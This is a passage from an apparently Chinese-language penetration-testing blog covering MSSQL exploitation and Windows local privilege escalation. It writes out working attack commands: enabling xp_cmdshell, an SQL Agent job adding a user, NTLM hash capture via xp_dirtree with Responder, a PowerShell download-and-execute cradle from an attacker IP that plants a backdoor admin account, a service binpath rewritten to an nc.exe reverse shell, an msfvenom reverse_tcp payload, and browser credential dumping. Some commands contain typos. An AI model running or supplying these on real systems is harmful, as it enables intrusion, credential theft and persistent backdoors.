+<figure class="highlight sql"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br><span class="line">3</span><br><span class="line">4</span><br><span class="line">5</span><br></pre></td><td class="code"><pre><span class="line"><span class="comment">-- 方式一</span></span><br><span class="line"><span class="keyword">EXEC</span> sp_addextendedproc <span class="string">&#x27;xp_cmdshell&#x27;</span>,<span class="string">&#x27;xplog70.dll&#x27;</span></span><br><span class="line"></span><br><span class="line"><span class="comment">-- 方式二</span></span><br><span class="line"><span class="keyword">EXEC</span> sp_addextendedproc xp_cmdshell,<span class="string">&#x27;C:\Program Files\Microsoft SQL Server\MSSQL\Binn\xplog70.dll&#x27;</span></span><br></pre></td></tr></table></figure>
+
+<p>2.xplog70.dll文件不存在</p>
+<figure class="highlight sql"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br><span class="line">3</span><br><span class="line">4</span><br><span class="line">5</span><br><span class="line">6</span><br><span class="line">7</span><br><span class="line">8</span><br><span class="line">9</span><br><span class="line">10</span><br><span class="line">11</span><br><span class="line">12</span><br><span class="line">13</span><br><span class="line">14</span><br><span class="line">15</span><br><span class="line">16</span><br><span class="line">17</span><br></pre></td><td class="code"><pre><span class="line"><span class="comment">--通过操作系统的job执行操作系统的命令</span></span><br><span class="line"><span class="keyword">DECLARE</span> <span class="variable">@jobID</span> uniqueidentifier, <span class="variable">@cmdvarchar</span>(<span class="number">1000</span>)</span><br><span class="line"></span><br><span class="line"><span class="comment">--定义要执行的操作系统命令</span></span><br><span class="line"><span class="keyword">SET</span> <span class="variable">@cmd</span> <span class="operator">=</span> <span class="string">&#x27;net user SpiderLabs TW-SPL5562/ADD&#x27;</span></span><br><span class="line"></span><br><span class="line"><span class="keyword">EXEC</span> msdb.dbo.sp_add_job <span class="variable">@job_name</span> <span class="operator">=</span><span class="string">&#x27;_tmp_MakeDirectory&#x27;</span>, <span class="variable">@enabled</span> <span class="operator">=</span> <span class="number">1</span>,<span class="variable">@start_step_id</span> <span class="operator">=</span> <span class="number">1</span>, <span class="variable">@owner_login_name</span><span class="operator">=</span><span class="string">&#x27;sa&#x27;</span>, <span class="variable">@job_id</span> <span class="operator">=</span> <span class="variable">@jobID</span> OUTPUT</span><br><span class="line"><span class="keyword">EXEC</span> msdb.dbo.sp_add_jobstep <span class="variable">@job_id</span> <span class="operator">=</span> <span class="variable">@jobID</span>,<span class="variable">@step_name</span> <span class="operator">=</span> <span class="string">&#x27;Create Backup Folder&#x27;</span>, <span class="variable">@step_id</span> <span class="operator">=</span> <span class="number">1</span>, <span class="variable">@subsystem</span> <span class="operator">=</span> <span class="string">&#x27;CMDEXEC&#x27;</span>,<span class="variable">@command</span> <span class="operator">=</span> <span class="variable">@cmd</span></span><br><span class="line"><span class="keyword">EXEC</span> msdb.dbo.sp_add_jobserver <span class="variable">@job_id</span> <span class="operator">=</span> <span class="variable">@jobID</span></span><br><span class="line"><span class="keyword">EXEC</span> msdb.dbo.sp_start_job <span class="variable">@job_id</span> <span class="operator">=</span> <span class="variable">@jobID</span>,<span class="variable">@output_flag</span> <span class="operator">=</span> <span class="number">0</span></span><br><span class="line"></span><br><span class="line">WAITFOR DELAY <span class="string">&#x27;000:00:05&#x27;</span> </span><br><span class="line">IF <span class="keyword">EXISTS</span> (<span class="keyword">SELECT</span> name <span class="keyword">FROM</span> msdb.dbo.sysjobsWHERE name <span class="operator">=</span> <span class="string">&#x27;_tmp_MakeDirectory&#x27;</span>)</span><br><span class="line"><span class="keyword">BEGIN</span></span><br><span class="line">EXECmsdb.dbo.sp_delete_job <span class="variable">@job_name</span> <span class="operator">=</span> <span class="string">&#x27;_tmp_MakeDirectory&#x27;</span></span><br><span class="line"><span class="keyword">END</span></span><br><span class="line">go</span><br></pre></td></tr></table></figure>
+
+<p><strong>xp_makewebtask存储过程开启</strong></p>
+<figure class="highlight sql"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br></pre></td><td class="code"><pre><span class="line"><span class="keyword">exec</span> sp_configure <span class="string">&#x27;Web Assistant Procedures&#x27;</span>, <span class="number">1</span></span><br><span class="line">RECONFIGURE</span><br></pre></td></tr></table></figure>
+
+
+<p><strong>6. xp_dirtree、xp_fileexit提权</strong><br>进入数据库后, 在服务器上打开远程文件将运行MsSql服务账号的NTLM哈希值发送到远程主机, 这是因为windows机器在打开UNC文件时会直接发送NTLM哈希值进行认证, 所以打开UNC时NTLM哈希会直接发送到远程主机445端口上, 在445端口监听并接收即可。<br>MsSql中可以通过<code>xp_DirTree</code>、<code>xp_fileexit</code>、<code>xp_cmdshell</code>等方式打开远程共享文件使服务器发送NTLM哈希值, 通过impacket的mssqlserver或Responder或自定义的SMB服务器等在攻击机器上开启SMB Server接收NTLM哈希值。拿到windows账号后, 开始进行提权windows提权。</p>
+<figure class="highlight bash"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br><span class="line">3</span><br><span class="line">4</span><br><span class="line">5</span><br><span class="line">6</span><br><span class="line">7</span><br><span class="line">8</span><br><span class="line">9</span><br></pre></td><td class="code"><pre><span class="line"><span class="comment"># 发送NTLM Hash</span></span><br><span class="line">EXEC Master.dbo.xp_DirTree <span class="string">&quot;\\&lt;ip&gt;\&lt;share&gt;&quot;</span>;</span><br><span class="line"></span><br><span class="line">EXEC Master.dbo.xp_fileexit <span class="string">&quot;\\&lt;ip&gt;\&lt;share&gt;&quot;</span>;</span><br><span class="line"></span><br><span class="line"><span class="comment"># 接收NTLM Hash</span></span><br><span class="line">$ smbserver.py -smb2support myshare /tmp</span><br><span class="line"></span><br><span class="line">$ responder -I eth0</span><br></pre></td></tr></table></figure>
+
+<p>攻击者接收到的NTLM Hash打印在shell的输出中, 格式为:</p>
+<figure class="highlight maxima"><table><tr><td class="gutter"><pre><span class="line">1</span><br></pre></td><td class="code"><pre><span class="line">mssql-svc::QUERIER:<span class="number">41414</span>********<span class="number">141</span>:32c3771953aadd26********d4bd9ab6:<span class="number">0101000000000000002b51864207</span>********19aa772e88b200000000010010005a0054006d0076007a0053004a006e00030010005a0054006d0076007a0053004a006e000200100047006d00570059004300780071007a000400100047006d00570059004300780071007a0007000800002b51864207d501060004000200000008003000300000000000000000000000003000009d0b4c505ba7e636ef96e2fd65ccaa49b274f02c869919f6be981402eeb5b4900a001000000000000000000000000000000000000900220063006900660073002f00310030002e00310030002e00310034002e00310031003100000000000000000000000000</span><br></pre></td></tr></table></figure>
+<p>其中, mssql-svc为用户名, QUERIER为MsSql所在机器的主机名, 后面的三段为NTLM Hash.</p>
+<p>拿到NTLM Hash后, 开始进行一些列的横向渗透, 考虑爆破NTLM Hash值、用NTLM Hash登陆MsSql、SMB等.<br>关于如何利用NTLM Hash进行横向渗透的内容, 请参考<a target="_blank" rel="noopener" href="https://www.hacklikeapornstar.com/all-pth-techniques/">path-to-hash</a>及其他互联网内容.</p>
+<h4 id="参考文章"><a href="#参考文章" class="headerlink" title="参考文章"></a>参考文章</h4><p><a target="_blank" rel="noopener" href="https://medium.com/@markmotig/how-to-capture-mssql-credentials-with-xp-dirtree-smbserver-py-5c29d852f478">how-to-capture-mssql-credentials-with-xp-dirtree-smbserver-py-5c29d852f478</a><br><a target="_blank" rel="noopener" href="https://www.trustwave.com/en-us/resources/blogs/spiderlabs-blog/wendels-small-hacking-tricks-microsoft-sql-server-edition/">wendels-small-hacking-tricks-microsoft-sql-server-edition</a><br><a target="_blank" rel="noopener" href="https://www.cnblogs.com/ichunqiu/p/7249516.html">详述MSSQL服务在渗透测试中的利用</a><br><a target="_blank" rel="noopener" href="https://github.com/SpiderLabs/Responder">Responder</a><br><a target="_blank" rel="noopener" href="https://medium.com/ethical-hacking-blog/mssql-connectivity-with-sqsh-debec7188104">mssql-client: sqsh</a><br><a target="_blank" rel="noopener" href="https://blog.netspi.com/hacking-sql-server-stored-procedures-part-3-sqli-and-user-impersonation/">攻击mssql的存储过程</a><br><a target="_blank" rel="noopener" href="https://www.4armed.com/blog/llmnr-nbtns-poisoning-using-responder/">llmnr-nbtns-poisoning-using-responder</a></p>
+<!--
+### 0x11 SMB
+Server Message Block是WIndows下的一个协议，
+-->
+
+<blockquote>
+<p>二、权限提升</p>
+</blockquote>
+<p>Windows单机下通用的提权方法为:</p>
+<ul>
+<li>0x20 内核</li>
+<li>0x21 服务</li>
+<li>0x22 dll</li>
+<li>0x23 注册表</li>
+<li>0x24 计划任务</li>
+<li>0x25 文件</li>
+<li>0x26 错误配置</li>
+</ul>
+<h3 id="0x20-内核"><a href="#0x20-内核" class="headerlink" title="0x20 内核"></a>0x20 内核</h3><p>Windows爆出过很多的本地提权漏洞，通过搜集exploit-db上的本地提权poc和对应的漏洞编号及补丁号再结合powershell script查看已打的补丁号就可以找到可利用本地提权漏洞，该部分的内容重在收集。<br>关于这部分内容，已经有前人总结并形成脚本，可自行在github上搜索。</p>
+<figure class="highlight sh"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br></pre></td><td class="code"><pre><span class="line"><span class="comment"># 查找已打的补丁号</span></span><br><span class="line">$ wmic qfe get Caption,Description,HotFixID,InstalldOn</span><br></pre></td></tr></table></figure>
+
+<h3 id="0x21-服务"><a href="#0x21-服务" class="headerlink" title="0x21 服务"></a>0x21 服务</h3><p>Windows下的服务常见的安全风险为：服务路径带空格且安装路径未用双引号闭合、不安全的服务权限</p>
+<h4 id="不带引号的服务路径"><a href="#不带引号的服务路径" class="headerlink" title="不带引号的服务路径"></a>不带引号的服务路径</h4><p><strong>简介</strong><br>Windows的目录支持空格, 含有空格的目录被引用时安全的做法是用双引号闭合路径, 如果含有空格的路径未闭合windows将从左向右开始解析, 比如: <code>C:\Program File\360 service\av.exe</code>, windows将先后查找:<code>C:\Program.exe</code>、<code>C:\Program File\360.exe</code>、<code>C:\Program File\360 service\av.exe</code>, 一旦找到经运行对应的文件.<br>Windows下的服务一般以SYSTEM权限或Administrator权限运行, 当服务的程序路径(BINARY_PATH_NAME)中包含空格时, 如果对应的目录可写则可以向目录中写入对应的恶意程序, 然后手工重启服务或等待服务重启时运行恶意程序进行提权.</p>
+<p><strong>PowerUp Exp</strong></p>
+<figure class="highlight mipsasm"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br></pre></td><td class="code"><pre><span class="line"><span class="comment"># 运行下面的命令将从远程下载powerup.ps并在内存中运行, 然后在unquoted service的可利用目录下写入恶意程序创建管理员账号: backdoor/Password123!</span></span><br><span class="line">$ powershell.exe -<span class="keyword">nop </span>-exec <span class="keyword">bypass </span><span class="string">&quot;IEX (New-Object Net.WebClient).DownloadString(&#x27;http://&lt;attack&#x27;s ip&gt;/PowerUp.ps1&#x27;); Write-ServiceBinary -ServiceName &lt;target service name&gt; -Path &lt;target service unquoted path&gt; -UserName backdoor -Password Password123!&quot;</span></span><br></pre></td></tr></table></figure>
+
+<h4 id="不安全的服务权限"><a href="#不安全的服务权限" class="headerlink" title="不安全的服务权限"></a>不安全的服务权限</h4><p>该提权方法与<strong>不安全的注册表权限</strong>类似, 但此处不修改服务的<strong>ImagePath</strong>注册表值而是修改服务的属性。<br>为了检查服务权限是否有漏洞, 可下载微软提供的工具AccessChk, 这是Microsoft的Sysinternals Suite中的一个工具, 可以从<a target="_blank" rel="noopener" href="http://technet.microsoft.com/en-us/sysinternals/bb842062.aspx">here</a>下载。</p>
+<p>sc查看服务信息</p>
+<figure class="highlight cmd"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br><span class="line">3</span><br><span class="line">4</span><br><span class="line">5</span><br><span class="line">6</span><br><span class="line">7</span><br><span class="line">8</span><br><span class="line">9</span><br><span class="line">10</span><br><span class="line">11</span><br><span class="line">12</span><br><span class="line">13</span><br><span class="line">14</span><br><span class="line">15</span><br></pre></td><td class="code"><pre><span class="line"># sc命令用于查询、配置和管理windows的服务</span><br><span class="line"><span class="function"></span></span><br><span class="line"><span class="function">C:\<span class="title">Windows</span>\<span class="title">system32</span>&gt; <span class="title">sc</span> <span class="title">qc</span> <span class="title">Spooler</span></span></span><br><span class="line"><span class="function">[<span class="title">SC</span>] <span class="title">QueryServiceConfig</span> <span class="title">SUCCESS</span></span></span><br><span class="line"><span class="function"><span class="title">SERVICE_NAME</span>: <span class="title">Spooler</span></span></span><br><span class="line"><span class="function">        <span class="title">TYPE</span>               : 110  <span class="title">WIN32_OWN_PROCESS</span> (<span class="title">interactive</span>)</span></span><br><span class="line"><span class="function">        <span class="title">START_TYPE</span>         : 2   <span class="title">AUTO_START</span></span></span><br><span class="line"><span class="function">        <span class="title">ERROR_CONTROL</span>      : 1   <span class="title">NORMAL</span></span></span><br><span class="line"><span class="function">        <span class="title">BINARY_PATH_NAME</span>   : <span class="title">C</span>:\<span class="title">Windows</span>\<span class="title">System32</span>\<span class="title">spoolsv.exe</span></span></span><br><span class="line"><span class="function">        <span class="title">LOAD_ORDER_GROUP</span>   : <span class="title">SpoolerGroup</span></span></span><br><span class="line"><span class="function">        <span class="title">TAG</span>                : 0</span></span><br><span class="line"><span class="function">        <span class="title">DISPLAY_NAME</span>       : <span class="title">Print</span> <span class="title">Spooler</span></span></span><br><span class="line"><span class="function">        <span class="title">DEPENDENCIES</span>       : <span class="title">RPCSS</span></span></span><br><span class="line"><span class="function">                           : <span class="title">http</span></span></span><br><span class="line"><span class="function">        <span class="title">SERVICE_START_NAME</span> : <span class="title">LocalSystem</span></span></span><br></pre></td></tr></table></figure>
+
+
+<p>用accesschk.exe查看服务的权限</p>
+<figure class="highlight cmd"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br><span class="line">3</span><br><span class="line">4</span><br><span class="line">5</span><br><span class="line">6</span><br><span class="line">7</span><br><span class="line">8</span><br><span class="line">9</span><br><span class="line">10</span><br><span class="line">11</span><br><span class="line">12</span><br><span class="line">13</span><br><span class="line">14</span><br><span class="line">15</span><br><span class="line">16</span><br><span class="line">17</span><br><span class="line">18</span><br><span class="line">19</span><br><span class="line">20</span><br><span class="line">21</span><br><span class="line">22</span><br><span class="line">23</span><br><span class="line">24</span><br></pre></td><td class="code"><pre><span class="line"># We can see the permissions that each user level has, you can also use &quot;accesschk.exe -ucqv *&quot; to list</span><br><span class="line">all services.</span><br><span class="line"><span class="function"></span></span><br><span class="line"><span class="function">C:\&gt; <span class="title">accesschk.exe</span> -<span class="title">ucqv</span> <span class="title">Spooler</span></span></span><br><span class="line"><span class="function"><span class="title">Spooler</span></span></span><br><span class="line"><span class="function">  <span class="title">R</span>  <span class="title">NT</span> <span class="title">AUTHORITY</span>\<span class="title">Authenticated</span> <span class="title">Users</span></span></span><br><span class="line"><span class="function">        <span class="title">SERVICE_QUERY_STATUS</span></span></span><br><span class="line"><span class="function">        <span class="title">SERVICE_QUERY_CONFIG</span></span></span><br><span class="line"><span class="function">        <span class="title">SERVICE_INTERROGATE</span></span></span><br><span class="line"><span class="function">        <span class="title">SERVICE_ENUMERATE_DEPENDENTS</span></span></span><br><span class="line"><span class="function">        <span class="title">SERVICE_USER_DEFINED_CONTROL</span></span></span><br><span class="line"><span class="function">        <span class="title">READ_CONTROL</span></span></span><br><span class="line"><span class="function">  <span class="title">R</span>  <span class="title">BUILTIN</span>\<span class="title">Power</span> <span class="title">Users</span></span></span><br><span class="line"><span class="function">        <span class="title">SERVICE_QUERY_STATUS</span></span></span><br><span class="line"><span class="function">        <span class="title">SERVICE_QUERY_CONFIG</span></span></span><br><span class="line"><span class="function">        <span class="title">SERVICE_INTERROGATE</span></span></span><br><span class="line"><span class="function">        <span class="title">SERVICE_ENUMERATE_DEPENDENTS</span></span></span><br><span class="line"><span class="function">        <span class="title">SERVICE_START</span></span></span><br><span class="line"><span class="function">        <span class="title">SERVICE_USER_DEFINED_CONTROL</span></span></span><br><span class="line"><span class="function">        <span class="title">READ_CONTROL</span></span></span><br><span class="line"><span class="function">  <span class="title">RW</span> <span class="title">BUILTIN</span>\<span class="title">Administrators</span></span></span><br><span class="line"><span class="function">        <span class="title">SERVICE_ALL_ACCESS</span></span></span><br><span class="line"><span class="function">  <span class="title">RW</span> <span class="title">NT</span> <span class="title">AUTHORITY</span>\<span class="title">SYSTEM</span></span></span><br><span class="line"><span class="function">        <span class="title">SERVICE_ALL_ACCESS</span></span></span><br></pre></td></tr></table></figure>
+
+
+<p>检查当前权限可操作的服务</p>
+<figure class="highlight cmd"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br><span class="line">3</span><br><span class="line">4</span><br><span class="line">5</span><br><span class="line">6</span><br><span class="line">7</span><br><span class="line">8</span><br><span class="line">9</span><br><span class="line">10</span><br><span class="line">11</span><br><span class="line">12</span><br><span class="line">13</span><br><span class="line">14</span><br><span class="line">15</span><br><span class="line">16</span><br><span class="line">17</span><br><span class="line">18</span><br><span class="line">19</span><br><span class="line">20</span><br><span class="line">21</span><br><span class="line">22</span><br><span class="line">23</span><br><span class="line">24</span><br><span class="line">25</span><br><span class="line">26</span><br><span class="line">27</span><br><span class="line">28</span><br><span class="line">29</span><br><span class="line">30</span><br><span class="line">31</span><br><span class="line">32</span><br><span class="line">33</span><br><span class="line">34</span><br><span class="line">35</span><br><span class="line">36</span><br><span class="line">37</span><br><span class="line">38</span><br><span class="line">39</span><br><span class="line">40</span><br><span class="line">41</span><br><span class="line">42</span><br></pre></td><td class="code"><pre><span class="line"># win10</span><br><span class="line"><span class="function">C:\<span class="title">Users</span>\<span class="title">b33f</span>\<span class="title">tools</span>\<span class="title">Sysinternals</span>&gt; <span class="title">accesschk.exe</span> -<span class="title">uwcqv</span> &quot;<span class="title">Authenticated</span> <span class="title">Users</span>&quot; *</span></span><br><span class="line"><span class="function"><span class="title">Accesschk</span> <span class="title">v6</span>.12 - <span class="title">Reports</span> <span class="title">effective</span> <span class="title">permissions</span> <span class="title">for</span> <span class="title">securable</span> <span class="title">objects</span></span></span><br><span class="line"><span class="function"><span class="title">Copyright</span> (<span class="title">C</span>) 2006-2017 <span class="title">Mark</span> <span class="title">Russinovich</span></span></span><br><span class="line"><span class="function"><span class="title">Sysinternals</span> - <span class="title">www.sysinternals.com</span></span></span><br><span class="line"><span class="function"></span></span><br><span class="line"><span class="function"><span class="title">Error</span> <span class="title">opening</span> <span class="title">Authenticated</span> <span class="title">Users</span>:</span></span><br><span class="line"><span class="function">?????????</span></span><br><span class="line"><span class="function"><span class="title">No</span> <span class="title">matching</span> <span class="title">objects</span> <span class="title">found</span>.</span></span><br><span class="line"><span class="function"># <span class="title">win</span> <span class="title">xp</span> <span class="title">xp1</span></span></span><br><span class="line"><span class="function"><span class="title">C</span>:\&gt; <span class="title">accesschk.exe</span> -<span class="title">uwcqv</span> &quot;<span class="title">Authenticated</span> <span class="title">Users</span>&quot; *</span></span><br><span class="line"><span class="function"><span class="title">RW</span> <span class="title">SSDPSRV</span></span></span><br><span class="line"><span class="function">        <span class="title">SERVICE_ALL_ACCESS</span></span></span><br><span class="line"><span class="function"><span class="title">RW</span> <span class="title">upnphost</span></span></span><br><span class="line"><span class="function">        <span class="title">SERVICE_ALL_ACCESS</span></span></span><br><span class="line"><span class="function"></span></span><br><span class="line"><span class="function"># 查服务权限</span></span><br><span class="line"><span class="function"><span class="title">C</span>:\&gt; <span class="title">accesschk.exe</span> -<span class="title">ucqv</span> <span class="title">SSDPSRV</span></span></span><br><span class="line"><span class="function"><span class="title">SSDPSRV</span></span></span><br><span class="line"><span class="function">  <span class="title">RW</span> <span class="title">NT</span> <span class="title">AUTHORITY</span>\<span class="title">SYSTEM</span></span></span><br><span class="line"><span class="function">        <span class="title">SERVICE_ALL_ACCESS</span></span></span><br><span class="line"><span class="function">  <span class="title">RW</span> <span class="title">BUILTIN</span>\<span class="title">Administrators</span></span></span><br><span class="line"><span class="function">        <span class="title">SERVICE_ALL_ACCESS</span></span></span><br><span class="line"><span class="function">  <span class="title">RW</span> <span class="title">NT</span> <span class="title">AUTHORITY</span>\<span class="title">Authenticated</span> <span class="title">Users</span></span></span><br><span class="line"><span class="function">        <span class="title">SERVICE_ALL_ACCESS</span></span></span><br><span class="line"><span class="function">  <span class="title">RW</span> <span class="title">BUILTIN</span>\<span class="title">Power</span> <span class="title">Users</span></span></span><br><span class="line"><span class="function">        <span class="title">SERVICE_ALL_ACCESS</span></span></span><br><span class="line"><span class="function">  <span class="title">RW</span> <span class="title">NT</span> <span class="title">AUTHORITY</span>\<span class="title">LOCAL</span> <span class="title">SERVICE</span></span></span><br><span class="line"><span class="function">        <span class="title">SERVICE_ALL_ACCESS</span></span></span><br><span class="line"><span class="function"></span></span><br><span class="line"><span class="function"><span class="title">C</span>:\&gt; <span class="title">accesschk.exe</span> -<span class="title">ucqv</span> <span class="title">upnphost</span></span></span><br><span class="line"><span class="function"><span class="title">upnphost</span></span></span><br><span class="line"><span class="function">  <span class="title">RW</span> <span class="title">NT</span> <span class="title">AUTHORITY</span>\<span class="title">SYSTEM</span></span></span><br><span class="line"><span class="function">        <span class="title">SERVICE_ALL_ACCESS</span></span></span><br><span class="line"><span class="function">  <span class="title">RW</span> <span class="title">BUILTIN</span>\<span class="title">Administrators</span></span></span><br><span class="line"><span class="function">        <span class="title">SERVICE_ALL_ACCESS</span></span></span><br><span class="line"><span class="function">  <span class="title">RW</span> <span class="title">NT</span> <span class="title">AUTHORITY</span>\<span class="title">Authenticated</span> <span class="title">Users</span></span></span><br><span class="line"><span class="function">        <span class="title">SERVICE_ALL_ACCESS</span></span></span><br><span class="line"><span class="function">  <span class="title">RW</span> <span class="title">BUILTIN</span>\<span class="title">Power</span> <span class="title">Users</span></span></span><br><span class="line"><span class="function">        <span class="title">SERVICE_ALL_ACCESS</span></span></span><br><span class="line"><span class="function">  <span class="title">RW</span> <span class="title">NT</span> <span class="title">AUTHORITY</span>\<span class="title">LOCAL</span> <span class="title">SERVICE</span></span></span><br><span class="line"><span class="function">        <span class="title">SERVICE_ALL_ACCESS</span></span></span><br></pre></td></tr></table></figure>
+
+<p>低权限用户可作为所有人权限操作服务的问题在XP SP2中被解决。该问题可作为通用的本地提权漏洞，通过重新配置服务，我们可以用SYSTEM权限运行指定的二进制文件。 eg:</p>
+<figure class="highlight cmd"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br><span class="line">3</span><br><span class="line">4</span><br><span class="line">5</span><br><span class="line">6</span><br><span class="line">7</span><br><span class="line">8</span><br><span class="line">9</span><br><span class="line">10</span><br><span class="line">11</span><br><span class="line">12</span><br><span class="line">13</span><br><span class="line">14</span><br><span class="line">15</span><br><span class="line">16</span><br></pre></td><td class="code"><pre><span class="line"># 此处选择unpnhost服务，上面查出的两个服务中任一个均可</span><br><span class="line"></span><br><span class="line"># 查服务信息</span><br><span class="line">sc qc upnphost</span><br><span class="line"></span><br><span class="line"># 配置服务的binpath路径</span><br><span class="line">sc config upnphost binpath= &quot;C:\nc.exe -nv <span class="number">127</span>.<span class="number">0</span>.<span class="number">0</span>.<span class="number">1</span> <span class="number">9988</span> -e C:\WINDOWS\System32\<span class="built_in">cmd</span>.exe&quot;</span><br><span class="line"></span><br><span class="line"># 修改服务的obj配置</span><br><span class="line">sc config upnphost obj= &quot;.\LocalSystem&quot; password= &quot;&quot;</span><br><span class="line"></span><br><span class="line"># 查询服务的配置</span><br><span class="line">sc qc upnphost</span><br><span class="line"></span><br><span class="line"># 重启服务</span><br><span class="line"><span class="built_in">net</span> <span class="built_in">start</span> upnphost</span><br></pre></td></tr></table></figure>
+
+<p>即使服务的权限配置不正确，我们也不总是拥有服务的完全访问权限。不同账号的权限如所示:</p>
+<figure class="highlight autoit"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br><span class="line">3</span><br><span class="line">4</span><br><span class="line">5</span><br></pre></td><td class="code"><pre><span class="line">SERVICE_CHANGE_CONFIG   可以配置服务的二进制程序Can reconfigure the service <span class="built_in">binary</span></span><br><span class="line">WRITE_DAC               可以配置权限, leading <span class="keyword">to</span> SERVICE_CHANGE_CONFIG</span><br><span class="line">WRITE_OWNER             可以成为所有者，配置权限</span><br><span class="line">GENERIC_WRITE           继承SERVICE_CHANGE_CONFIG的权限</span><br><span class="line">GENERIC_ALL             继承SERVICE_CHANGE_CONFIG的权限</span><br></pre></td></tr></table></figure>
+
+<h3 id="0x22-dll"><a href="#0x22-dll" class="headerlink" title="0x22. dll"></a>0x22. dll</h3><p>常见的dll提权方式为DLL注入和DLL劫持，具体原理及利用手法后续研究和总结。</p>
+<h4 id="dll劫持"><a href="#dll劫持" class="headerlink" title="dll劫持"></a>dll劫持</h4><p>原理: 当windows应用动态加载动态链接库(dll)时, 如果没有指定完整路径名, windows将尝试搜索预定义的路径来定位待加载的dll。 如果攻击者可以控制预定义路径中的任何一个就有可能导致dll劫持。</p>
+<p>进程动态加载dll时, 系统会按如下顺序加载dll:</p>
+<ul>
+<li>应用程序加载的目录</li>
+<li>系统目录</li>
+<li>16位的系统目录</li>
+<li>windows目录</li>
+<li>当前目录</li>
+<li>PATH环境变量中列出的目录</li>
+</ul>
+<p>为了利用dll劫持, 我们需要:</p>
+<ul>
+<li>检查进程查找的dll是否存在与磁盘上</li>
+<li>如果不存在, 将恶意dll放置在上述任一目录中即可</li>
+<li>如果存在, 尝试将恶意dll放在更高优先级的目录中</li>
+</ul>
+<h4 id="2-dll注入"><a href="#2-dll注入" class="headerlink" title="2.dll注入"></a>2.dll注入</h4><p>待总结</p>
+<h3 id="0x23-注册表"><a href="#0x23-注册表" class="headerlink" title="0x23 注册表"></a>0x23 注册表</h3><p>WIndows下的注册表类似于windows系统的数据库，记载windows系统的配置并改变windows系统的行为；默认情况下，注册表的权限是安全的，但是，在企业中可能有各种原因导致需要修改注册表的权限来确保第权限的业务方操作对应的注册表内容，如果这个过程没有配置好权限就可能导致提权。<br>关于注册表提权的手法后续研究和总结。</p>
+<h3 id="0x24-计划任务-Administrator-to-SYSTEM"><a href="#0x24-计划任务-Administrator-to-SYSTEM" class="headerlink" title="0x24 计划任务(Administrator to SYSTEM)"></a>0x24 计划任务(Administrator to SYSTEM)</h3><p><strong>Tips</strong> 该方法仅使用与Windows 2000、XP或2003计算机, 必须拥有本地管理员权限才能管理计划任务, 因为计划任务的创建和修改必须使用管理员权限的账号, 如果是一个普通用户权限的账户或meterpreter会话则无法利用此方法提权。</p>
+<p>在Windows 2000、XP或2003计算机上，计划任务以SYSTEM权限运行, 这意味这如果我们创建一个执行恶意文件的计划任务, 恶意文件将以SYSTEM权限执行</p>
+<p>相关命令</p>
+<figure class="highlight nix"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br><span class="line">3</span><br><span class="line">4</span><br><span class="line">5</span><br><span class="line">6</span><br><span class="line">7</span><br><span class="line">8</span><br></pre></td><td class="code"><pre><span class="line"><span class="comment"># msf创建反弹shell</span></span><br><span class="line">$ msgvenom <span class="operator">-</span>p windows<span class="symbol">/meterpreter/reverse_tcp</span> <span class="operator">-</span>e x86<span class="symbol">/shikata_ga_na</span> LHOST<span class="operator">=</span><span class="operator">&lt;</span>your ip<span class="operator">&gt;</span> LPORT<span class="operator">=</span><span class="operator">&lt;</span>your port<span class="operator">&gt;</span> <span class="operator">-</span>f exe <span class="operator">-</span>o Payload.exe</span><br><span class="line"></span><br><span class="line"><span class="comment"># cmd命令开启计划任务(必须以管理员权限运行)</span></span><br><span class="line">$ net start <span class="string">&quot;Task Scheduler&quot;</span></span><br><span class="line"></span><br><span class="line"><span class="comment"># 创建计划任务</span></span><br><span class="line">$ at <span class="number">06</span>:<span class="number">42</span> <span class="symbol">/interactive</span> <span class="string">&quot;C:<span class="char escape_">\D</span>ocuments and Settings<span class="char escape_">\t</span>est<span class="char escape_">\L</span>ocal Settings<span class="char escape_">\T</span>emp<span class="char escape_">\P</span>ayload.exe&quot;</span></span><br></pre></td></tr></table></figure>
+
+<h3 id="0x25-文件"><a href="#0x25-文件" class="headerlink" title="0x25. 文件"></a>0x25. 文件</h3><p>Windows，作为用户量最大的个人PC霸占着大部分企业的办公电脑系统，办公电脑中又经常保存开发环境、测试环境、生产环境的各种机器账号和密码；所以，对于文件中密钥的搜集是提权中重要且成本低的手法。<br>目前已经有大量的工具用于提取windows系统中文件中的密码，这些文件包括：浏览器的数据文件、远程控制工具的数据文件、组策略首选项文件、Windows密钥文件</p>
+<h4 id="从浏览器文件中提取凭证"><a href="#从浏览器文件中提取凭证" class="headerlink" title="从浏览器文件中提取凭证"></a>从浏览器文件中提取凭证</h4><p>chrome: <a target="_blank" rel="noopener" href="https://github.com/hassaanaliw/chromepass">chromepass</a><br>firefox: <a target="_blank" rel="noopener" href="https://github.com/unode/firefox_decrypt">firefox_decrypt</a></p>
+<figure class="highlight sh"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br></pre></td><td class="code"><pre><span class="line">$ python chromepass.py -d</span><br><span class="line">$ python firefox_decrypt.py</span><br></pre></td></tr></table></figure>
+
+<h4 id="从远控工具中提取凭证"><a href="#从远控工具中提取凭证" class="headerlink" title="从远控工具中提取凭证"></a>从远控工具中提取凭证</h4><p>PuTTY, WinSCP, FileZilla, SuperPuTTY, and RDP<a target="_blank" rel="noopener" href="https://github.com/Arvanaghi/SessionGopher">here</a>、mRemoteNG<a target="_blank" rel="noopener" href="https://github.com/kmahyyg/mremoteng-decrypt">here</a></p>
